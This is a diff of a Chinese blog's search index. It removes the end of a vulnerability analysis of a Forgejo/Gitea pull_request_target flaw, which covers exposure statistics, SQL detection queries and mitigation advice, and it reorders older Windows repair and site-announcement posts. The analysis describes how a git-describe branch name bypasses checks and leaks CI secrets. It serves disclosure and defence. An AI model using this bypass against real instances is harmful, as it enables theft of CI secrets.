-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798149633194-4mn7k-gitea_version_matrix.png?v=1" alt="Gitea / Gitea dev / Gogs 版本矩阵" /></p>
-<p>Gogs 这边没有 Actions 模块，也不存在  <code>pull_request_target</code> ；它的  <code>HasBranch</code> / <code>RepoHasBranch</code>  走  <code>git show-ref --verify --end-of-options refs/heads/&lt;name&gt;</code> ，精确匹配 ref，不解析 revision 表达式；建 PR 前  <code>comparePull</code>  先  <code>if !baseGitRepo.HasBranch(ctx, base) return 404</code> 。所以 Gogs 0.14.4 和 main 都不在这条链上。</p>
-<h2 id="五-公网暴露面79-台可达-forgejo-里-671-仍在受影响版本"><a class="anchor" href="#五-公网暴露面79-台可达-forgejo-里-671-仍在受影响版本">#</a> 五、公网暴露面：79 台可达 Forgejo 里 67.1% 仍在受影响版本</h2>
-<p>写稿时我们顺手做了一轮只读测绘：把公开的实例列表和搜索引擎里的 “Powered by Forgejo” / “Gitea: Git with a cup of coffee” 命中并起来，去重得到 149 个域名；每个域名只打三个只读 GET—— <code>/api/v1/version</code> 、 <code>/user/sign_up</code> 、 <code>/api/v1/repos/search?limit=30</code> ——84 台有响应（Forgejo 79，Gitea 5）。没登录、没提交任何表单、没碰业务数据。</p>
-<p><strong>版本分布（79 台 Forgejo）</strong></p>
-<ul>
-<li>受影响（15.0.x &lt; 15.0.15、16.x、17.0.0–17.0.4）：53 台，67.1%</li>
-<li>已修（17.0.5 ×20、15.0.15 ×1）：21 台，26.6%</li>
-<li>11.x 老版 2 台；dev 版 3 台</li>
-</ul>
-<p>单看版本号，17.0.5 有 20 台、17.0.4 还有 16 台 —— 补丁发了两天，停在 17.0.4 的比升上 17.0.5 的少不了几台。</p>
-<p><strong>配置特征</strong></p>
-<ul>
-<li>Actions 在用：79 台里 58 台（73.4%）；53 台受影响实例里 39 台（73.6%）</li>
-<li>开放注册：79 台里 9 台（11.4%）的  <code>/user/sign_up</code>  直接给邮箱注册表单；50 台明确关闭；20 台被 Anubis / Cloudflare 挡住看不出</li>
-<li>三样凑齐（受影响 + Actions 在用 + 开放注册）：5 台 —— 版本分别是 17.0.3、15.0.14、15.0.11、17.0.2、15.0.14</li>
-<li>另有 8 台是「受影响 + Actions 在用 + 注册状态被 Anubis/CF 挡住」；26 台是「受影响 + Actions 在用 + 注册关闭」</li>
-</ul>
-<p><strong>Gitea 那 5 台</strong>：28.3.0 一台（按本文前面的同源分析在射程内）、29.0.0-dev 一台（已缓解）、1.27.3 两台、1.15.9 一台。</p>
-<p>口径说明： <code>has_actions</code>  取的是  <code>/api/v1/repos/search</code>  最近 30 个公开仓库的仓库字段，是抽样，不是实例级开关；「开放注册」只看  <code>/user/sign_up</code>  给不给带  <code>name=&quot;email&quot;</code>  的注册表单，没区分「注册需管理员批准」。全程只读三个 GET，没登录、没提交任何表单、没碰业务数据。</p>
-<p>三样凑齐的 5 台未列名单，避免指路。</p>
-<h2 id="六-修复面与检测"><a class="anchor" href="#六-修复面与检测">#</a> 六、修复面与检测</h2>
-<p>截至 2026-12-25，Gitea 官方没有发布对应 advisory；公开的 NVD/GHSA/Corgea/ostorlab/rescana 分析也都只写了 Forgejo。我们把代码和本机实测整理在这里：28.5.0 接上  <code>act_runner</code>  后， <code>pull_request_target</code>  以  <code>need_approval=0</code>  实跑，secret 被编成 base64 从 runner 日志带出。建议 Gitea 28.5.0 用户先按临时缓解处理：关闭 Actions，或至少禁止 fork PR 触发  <code>pull_request_target</code> ；等 Gitea 把 #40440 和 PR 创建校验一起 backport 到稳定版再恢复。</p>
-<p>如果要在自己的实例里排查，可以先从 PR 的 base 名称入手：</p>
-<figure class="highlight sql"><table><tr><td class="code"><pre><span class="line"><span class="comment">-- Gitea 28.5.0 SQLite</span></span><br><span class="line"><span class="keyword">SELECT</span> <span class="keyword">id</span>, base_branch, head_branch</span><br><span class="line"><span class="keyword">FROM</span> pull_request</span><br><span class="line"><span class="keyword">WHERE</span> base_branch GLOB <span class="string">&#x27;*-g[0-9a-f]*&#x27;</span>;</span><br></pre></td></tr></table></figure>
-<p>再关联  <code>action_run</code> ，看  <code>trigger_event='pull_request_target'</code>  且  <code>workflow_commit_sha</code>  不等于 base 仓库默认分支 head 的记录：</p>
-<figure class="highlight sql"><table><tr><td class="code"><pre><span class="line"><span class="keyword">SELECT</span> <span class="keyword">id</span>, trigger_event, workflow_id, workflow_commit_sha,</span><br><span class="line">       is_fork_pull_request, need_approval</span><br><span class="line"><span class="keyword">FROM</span> action_run</span><br><span class="line"><span class="keyword">WHERE</span> trigger_event = <span class="string">&#x27;pull_request_target&#x27;</span></span><br><span class="line">  <span class="keyword">AND</span> workflow_commit_sha <span class="keyword">NOT</span> <span class="keyword">IN</span> (</span><br><span class="line">    <span class="keyword">SELECT</span> commit_id <span class="keyword">FROM</span> branch</span><br><span class="line">    <span class="keyword">WHERE</span> <span class="keyword">name</span> = <span class="string">&#x27;main&#x27;</span> <span class="keyword">AND</span> repo_id = action_run.repo_id</span><br><span class="line">  );</span><br></pre></td></tr></table></figure>
-<p>对写检测规则的人来说，这里还有一个容易漏掉的点：不要只匹配标准的  <code>git describe</code>  输出格式。describe 串里的 tag 段可以是任意字符串，真正起作用的是末尾的  <code>-g&lt;hex&gt;</code> ；只按  <code>v1.0-1-g...</code>  这种模板去匹配，会漏掉  <code>main-1-g...</code> 、 <code>foo-1-g...</code>  这类同样能被 git 解析的变体。更稳的检测是直接看 PR 的 base 是否等于仓库里真实存在的分支名，而不是做字符串正则。</p>
-<p>最后放一张本机靶场的证据图：</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798151154263-rmjyq-gitea_lab_evidence.png?v=1" alt="Gitea 28.5.0 本机靶场证据" /></p>
-<h2 id="七-结论"><a class="anchor" href="#七-结论">#</a> 七、结论</h2>
-<ul>
-<li>Gitea 28.5.0（当前 stable）和 Forgejo 15.0.14 共享同一条 base ref →  <code>GetCommit</code>  →  <code>DetectWorkflows</code>  链， <code>IsBranchExist</code>  的  <code>cat-file</code>  判断会被 describe 形态的 revision 表达式骗过。</li>
-<li>本机 28.5.0 实测：describe base 的 PR #4 返回 201， <code>merge_base</code>  指向 PR #3 的 head commit； <code>action_run</code>  #2 以  <code>need_approval=0</code>  实跑成功，runner 日志里的 base64 解码得到靶场  <code>FLAG</code> 。29.0.0-dev 由 #40440 改成 default branch 读取后  <code>action_run=0</code> ，但 PR 创建校验仍缺。</li>
-<li>Gogs 无 Actions、分支校验用  <code>show-ref --verify</code> ，不受影响。</li>
-<li>Gitea 官方尚未发 advisory；建议先关闭 Actions 或限制 fork PR 的 target 事件，等稳定版修复。</li>
-</ul>
-]]></content>
-      <categories>
-        <category>计算机科学</category>
-      </categories>
-      <tags>
-        <tag>CVE-2026-159194</tag>
-        <tag>Forgejo</tag>
-        <tag>漏洞分析</tag>
-        <tag>Gitea</tag>
-        <tag>Git</tag>
       </tags>
   </entry>
   <entry>
@@ -2376,95 +2376,6 @@
       </tags>
   </entry>
   <entry>
-    <title>win10系统重置教程(可进入系统)</title>
-    <url>/2022/01/26/win10%E7%B3%BB%E7%BB%9F%E9%87%8D%E7%BD%AE%E6%95%99%E7%A8%8B-%E5%8F%AF%E8%BF%9B%E5%85%A5%E7%B3%BB%E7%BB%9F/</url>
-    <content><![CDATA[<p><strong>键盘按 WIN+I 打开 WIn10/11 的系统设置；</strong></p>
-<p><img data-src="https://image.wawacm.com/wawacdn/202201262122194.png" alt="" /></p>
-<p>这边以 WIn11 设置为例，不影响教程；</p>
-<p><img data-src="https://image.wawacm.com/wawacdn/202201262124833.png" alt="" /></p>
-<p><strong>左上角搜索栏搜索 “重置”，并点击重置此电脑；</strong></p>
-<p>然后点重置此电脑 / 初始化，即可。</p>
-<p>建议选择保留文件重置，否则您的电脑文件会消失哦！</p>
-<p>但重要文件还是建议备份一下的！</p>
-]]></content>
-      <categories>
-        <category>计算机科学</category>
-      </categories>
-      <tags>
-        <tag>重置</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>修复系统</title>
-    <url>/2022/01/27/%E4%BF%AE%E5%A4%8D%E7%B3%BB%E7%BB%9F/</url>
-    <content><![CDATA[<h1 id="一般电脑修复"><a class="anchor" href="#一般电脑修复">#</a> 一般电脑修复</h1>
-<p><img data-src="https://image.wawacm.com/wawacdn/202201271820838.png" alt="" /></p>
-<p>1. 单击开始菜单栏，输入 CMD，然后右键命令提示符，选择以管理员身份运行；</p>
-<p><img data-src="https://image.wawacm.com/wawacdn/202201271825151.png" alt="" /></p>
-<ol start="2">
-<li>
-<p>在命令提示符框中输入：</p>
-<figure class="highlight plain"><table><tr><td class="code"><pre><span class="line">sfc&#x2F;scannow</span><br></pre></td></tr></table></figure>
-<p>（可直接复制粘贴）。</p>
-</li>
-<li>
-<p>然后回车；</p>
-</li>
-<li>
-<p>等待大约 5 分钟的样子，如果系统有错误文件，就能检测并修复系统中出错的文件；</p>
-</li>
-</ol>
-<p><img data-src="https://image.wawacm.com/wawacdn/202201271826742.png" alt="" /></p>
-<p>5. 在开始菜单栏搜索 powershell ，同样右键以管理员身份运行；在命令提示符下键入以下命令：</p>
-<figure class="highlight plain"><table><tr><td class="code"><pre><span class="line">DISM.exe &#x2F;Online &#x2F;Cleanup-image &#x2F;Restorehealth</span><br></pre></td></tr></table></figure>
-<p>回车即可；</p>
-<p><img data-src="https://image.wawacm.com/wawacdn/202201271912416.png" alt="" /></p>
-<h1 id="其他修复"><a class="anchor" href="#其他修复">#</a> 其他修复</h1>
-<p>其他修复命令 (在 CMD 下使用，以下命令仅修复特定系统错误)</p>
-<p>(1) 检查引导是否损坏的命令：</p>
-<figure class="highlight plain"><table><tr><td class="code"><pre><span class="line">bcdedit &#x2F;enum</span><br></pre></td></tr></table></figure>
-<p>(2) 找到坏扇区并恢复可读取的信息的命令：</p>
-<figure class="highlight plain"><table><tr><td class="code"><pre><span class="line">chkdsk &#x2F;r</span><br></pre></td></tr></table></figure>
-<p>(4) 修复 Windows 10 的主引导记录并重建 BCD 配置文件的命令：</p>
-<figure class="highlight plain"><table><tr><td class="code"><pre><span class="line">BOOTREC &#x2F;SCANOS</span><br><span class="line"></span><br><span class="line">BOOTREC &#x2F;FIXMBR</span><br><span class="line"></span><br><span class="line">BOOTREC &#x2F;FIXBOOT</span><br><span class="line"></span><br><span class="line">BOOTREC &#x2F;REBUILDBCD</span><br><span class="line"></span><br><span class="line"></span><br></pre></td></tr></table></figure>
-]]></content>
-      <categories>
-        <category>计算机科学</category>
-      </categories>
-      <tags>
-        <tag>系统</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>公告-2022/1/27</title>
-    <url>/2022/01/27/%E5%85%AC%E5%91%8A-2022-1-27/</url>
-    <content><![CDATA[<h1 id="1网站ssl安全"><a class="anchor" href="#1网站ssl安全">#</a> 1. 网站 SSL 安全</h1>
-<p>娃娃团队现在开始对旗下的所有静态网站，考虑到访问速度原因，解除网站 SSL 强制跳转 (并不代表不启用 SSL)；</p>
-<p>动态网站按照惯例强制跳转，并且采用最新的 SSL 加密方式；</p>
-<h1 id="2问答关闭"><a class="anchor" href="#2问答关闭">#</a> 2. 问答关闭</h1>
-<p>问答系统由于用户访问较少以及提问方式复杂等原因，于现在开始正式关站，全部线路暂停访问。</p>
-<h1 id="3云黑系统"><a class="anchor" href="#3云黑系统">#</a> 3. 云黑系统</h1>
-<p>娃娃团队于 2020/1/24 正式上线<span class="exturl" data-url="aHR0cHM6Ly9jaGVhdC53YXdhY20uY29tLw==">云黑系统</span></p>
-<h1 id="4境外与境内网站公布"><a class="anchor" href="#4境外与境内网站公布">#</a> 4. 境外与境内网站公布</h1>
-<p>娃娃团队考虑到中国大陆境内采取 ICP 备案，且路由线路问题，采取境内外分线分域名模式。</p>
-<p>娃娃团队官方博客：</p>
-<p><span class="exturl" data-url="aHR0cDovL2Jsb2cud2F3YWNtLmNvbS8=">境内线路</span></p>
-<p><a href="http://blog.wxl.pw/">境外线路</a></p>
-<p>官网:</p>
-<p><span class="exturl" data-url="aHR0cDovL29zLndhd2FjbS5jb20v">境内线路</span></p>
-<p><span class="exturl" data-url="aHR0cDovL3d3dy55YXZhLnB3Lw==">境外线路</span></p>
-<p>其他网站无影响；</p>
-<h1 id="5网站防御"><a class="anchor" href="#5网站防御">#</a> 5. 网站防御</h1>
-<p>娃娃团队对 sec，love，cheat 等网站加入了 WAF 防御</p>
-<p>海外采取 CF PRO 版加回原 WAF 中间节点加源站主机云锁防御</p>
-<p>国内采取融合 CDN 加回原 WAF 中间节点加源站主机安全狗防御</p>
-<p>SEC 的 CC 防御测试：95M DDOS 防御测试 (因加入了 CDN 仅测试源站):150G</p>
-<p>love 的 CC 防御测试：5M DDOS 防御测试 (因加入了 CDN 仅测试源站):10G</p>
-<p>cheat 的 CC 防御测试：30M DDOS 防御测试 (因加入了 CDN 仅测试源站):10G</p>
-<p><span class="exturl" data-url="aHR0cDovL3d3dy55YXZhLnB3">www.yava.pw</span> 、 <span class="exturl" data-url="aHR0cDovL2Fib3V0Lndhd2FjbS5jb20=">about.wawacm.com</span>、<span class="exturl" data-url="aHR0cDovL3JhbmRvbXBhc3Mud2F3YWNtLmNvbQ==">randompass.wawacm.com</span>、<span class="exturl" data-url="aHR0cDovL2ltYWdlY29tcHJlc3Npb24ud2F3YWNtLmNvbQ==">imagecompression.wawacm.com</span>、blog.wxl.pw 无视任何攻击；</p>
-]]></content>
-  </entry>
-  <entry>
     <title>关闭系统更新</title>
     <url>/2023/03/19/%E5%85%B3%E9%97%AD%E7%B3%BB%E7%BB%9F%E6%9B%B4%E6%96%B0/</url>
     <content><![CDATA[<p>1、同时按下键盘的 Win+R 键，在弹出的运行框内输入 services.msc 后点确定。</p>
@@ -3151,5 +3062,94 @@
       <tags>
         <tag>线路</tag>
       </tags>
+  </entry>
+  <entry>
+    <title>修复系统</title>
+    <url>/2022/01/27/%E4%BF%AE%E5%A4%8D%E7%B3%BB%E7%BB%9F/</url>
+    <content><![CDATA[<h1 id="一般电脑修复"><a class="anchor" href="#一般电脑修复">#</a> 一般电脑修复</h1>
+<p><img data-src="https://image.wawacm.com/wawacdn/202201271820838.png" alt="" /></p>
+<p>1. 单击开始菜单栏，输入 CMD，然后右键命令提示符，选择以管理员身份运行；</p>
+<p><img data-src="https://image.wawacm.com/wawacdn/202201271825151.png" alt="" /></p>
+<ol start="2">
+<li>
+<p>在命令提示符框中输入：</p>
+<figure class="highlight plain"><table><tr><td class="code"><pre><span class="line">sfc&#x2F;scannow</span><br></pre></td></tr></table></figure>
+<p>（可直接复制粘贴）。</p>
+</li>
+<li>
+<p>然后回车；</p>
+</li>
+<li>
+<p>等待大约 5 分钟的样子，如果系统有错误文件，就能检测并修复系统中出错的文件；</p>
+</li>
+</ol>
+<p><img data-src="https://image.wawacm.com/wawacdn/202201271826742.png" alt="" /></p>
+<p>5. 在开始菜单栏搜索 powershell ，同样右键以管理员身份运行；在命令提示符下键入以下命令：</p>
+<figure class="highlight plain"><table><tr><td class="code"><pre><span class="line">DISM.exe &#x2F;Online &#x2F;Cleanup-image &#x2F;Restorehealth</span><br></pre></td></tr></table></figure>
+<p>回车即可；</p>
+<p><img data-src="https://image.wawacm.com/wawacdn/202201271912416.png" alt="" /></p>
+<h1 id="其他修复"><a class="anchor" href="#其他修复">#</a> 其他修复</h1>
+<p>其他修复命令 (在 CMD 下使用，以下命令仅修复特定系统错误)</p>
+<p>(1) 检查引导是否损坏的命令：</p>
+<figure class="highlight plain"><table><tr><td class="code"><pre><span class="line">bcdedit &#x2F;enum</span><br></pre></td></tr></table></figure>
+<p>(2) 找到坏扇区并恢复可读取的信息的命令：</p>
+<figure class="highlight plain"><table><tr><td class="code"><pre><span class="line">chkdsk &#x2F;r</span><br></pre></td></tr></table></figure>
+<p>(4) 修复 Windows 10 的主引导记录并重建 BCD 配置文件的命令：</p>
+<figure class="highlight plain"><table><tr><td class="code"><pre><span class="line">BOOTREC &#x2F;SCANOS</span><br><span class="line"></span><br><span class="line">BOOTREC &#x2F;FIXMBR</span><br><span class="line"></span><br><span class="line">BOOTREC &#x2F;FIXBOOT</span><br><span class="line"></span><br><span class="line">BOOTREC &#x2F;REBUILDBCD</span><br><span class="line"></span><br><span class="line"></span><br></pre></td></tr></table></figure>
+]]></content>
+      <categories>
+        <category>计算机科学</category>
+      </categories>
+      <tags>
+        <tag>系统</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>win10系统重置教程(可进入系统)</title>
+    <url>/2022/01/26/win10%E7%B3%BB%E7%BB%9F%E9%87%8D%E7%BD%AE%E6%95%99%E7%A8%8B-%E5%8F%AF%E8%BF%9B%E5%85%A5%E7%B3%BB%E7%BB%9F/</url>
+    <content><![CDATA[<p><strong>键盘按 WIN+I 打开 WIn10/11 的系统设置；</strong></p>
+<p><img data-src="https://image.wawacm.com/wawacdn/202201262122194.png" alt="" /></p>
+<p>这边以 WIn11 设置为例，不影响教程；</p>
+<p><img data-src="https://image.wawacm.com/wawacdn/202201262124833.png" alt="" /></p>
+<p><strong>左上角搜索栏搜索 “重置”，并点击重置此电脑；</strong></p>
+<p>然后点重置此电脑 / 初始化，即可。</p>
+<p>建议选择保留文件重置，否则您的电脑文件会消失哦！</p>
+<p>但重要文件还是建议备份一下的！</p>
+]]></content>
+      <categories>
+        <category>计算机科学</category>
+      </categories>
+      <tags>
+        <tag>重置</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>公告-2022/1/27</title>
+    <url>/2022/01/27/%E5%85%AC%E5%91%8A-2022-1-27/</url>
+    <content><![CDATA[<h1 id="1网站ssl安全"><a class="anchor" href="#1网站ssl安全">#</a> 1. 网站 SSL 安全</h1>
+<p>娃娃团队现在开始对旗下的所有静态网站，考虑到访问速度原因，解除网站 SSL 强制跳转 (并不代表不启用 SSL)；</p>
+<p>动态网站按照惯例强制跳转，并且采用最新的 SSL 加密方式；</p>
+<h1 id="2问答关闭"><a class="anchor" href="#2问答关闭">#</a> 2. 问答关闭</h1>
+<p>问答系统由于用户访问较少以及提问方式复杂等原因，于现在开始正式关站，全部线路暂停访问。</p>
+<h1 id="3云黑系统"><a class="anchor" href="#3云黑系统">#</a> 3. 云黑系统</h1>
+<p>娃娃团队于 2020/1/24 正式上线<span class="exturl" data-url="aHR0cHM6Ly9jaGVhdC53YXdhY20uY29tLw==">云黑系统</span></p>
+<h1 id="4境外与境内网站公布"><a class="anchor" href="#4境外与境内网站公布">#</a> 4. 境外与境内网站公布</h1>
+<p>娃娃团队考虑到中国大陆境内采取 ICP 备案，且路由线路问题，采取境内外分线分域名模式。</p>
+<p>娃娃团队官方博客：</p>
+<p><span class="exturl" data-url="aHR0cDovL2Jsb2cud2F3YWNtLmNvbS8=">境内线路</span></p>
+<p><a href="http://blog.wxl.pw/">境外线路</a></p>
+<p>官网:</p>
+<p><span class="exturl" data-url="aHR0cDovL29zLndhd2FjbS5jb20v">境内线路</span></p>
+<p><span class="exturl" data-url="aHR0cDovL3d3dy55YXZhLnB3Lw==">境外线路</span></p>
+<p>其他网站无影响；</p>
+<h1 id="5网站防御"><a class="anchor" href="#5网站防御">#</a> 5. 网站防御</h1>
+<p>娃娃团队对 sec，love，cheat 等网站加入了 WAF 防御</p>
+<p>海外采取 CF PRO 版加回原 WAF 中间节点加源站主机云锁防御</p>
+<p>国内采取融合 CDN 加回原 WAF 中间节点加源站主机安全狗防御</p>
+<p>SEC 的 CC 防御测试：95M DDOS 防御测试 (因加入了 CDN 仅测试源站):150G</p>
+<p>love 的 CC 防御测试：5M DDOS 防御测试 (因加入了 CDN 仅测试源站):10G</p>
+<p>cheat 的 CC 防御测试：30M DDOS 防御测试 (因加入了 CDN 仅测试源站):10G</p>
+<p><span class="exturl" data-url="aHR0cDovL3d3dy55YXZhLnB3">www.yava.pw</span> 、 <span class="exturl" data-url="aHR0cDovL2Fib3V0Lndhd2FjbS5jb20=">about.wawacm.com</span>、<span class="exturl" data-url="aHR0cDovL3JhbmRvbXBhc3Mud2F3YWNtLmNvbQ==">randompass.wawacm.com</span>、<span class="exturl" data-url="aHR0cDovL2ltYWdlY29tcHJlc3Npb24ud2F3YWNtLmNvbQ==">imagecompression.wawacm.com</span>、blog.wxl.pw 无视任何攻击；</p>
+]]></content>
   </entry>
 </search>
